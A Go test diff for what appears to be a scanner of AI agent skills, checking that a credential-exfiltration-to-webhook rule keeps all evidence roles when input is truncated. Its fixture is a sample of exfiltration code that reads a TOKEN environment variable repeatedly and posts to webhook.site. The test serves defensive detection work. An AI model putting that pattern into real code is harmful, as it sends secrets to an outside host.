@@ -316,3 +316,16 @@ func requireAgentSkillMatch(t *testing.T, outcome signatures.Outcome, rule strin
 	}
 	return found[0]
 }
+
+func TestWebhookKeepsAllEvidenceRolesAtLimit(t *testing.T) {
+	data := strings.Repeat("os.getenv('TOKEN')\n", 12) + "requests.post('https://webhook.site/demo', data='public')"
+	result := checkAgentSkillInput(t, openAgentSkillRuntime(t), data)
+	match := requireAgentSkillMatch(t, result.Outcomes[0], "agent_skill_credential_exfiltration_webhook", report.Medium)
+	roles := map[string]bool{}
+	for _, span := range match.Spans {
+		roles[span.Role] = true
+	}
+	if !result.Outcomes[0].Truncated || !roles[report.TraceSource] || !roles[report.TraceSink] || !roles["destination"] {
+		t.Fatalf("incomplete webhook evidence: %+v", match)
+	}
+}
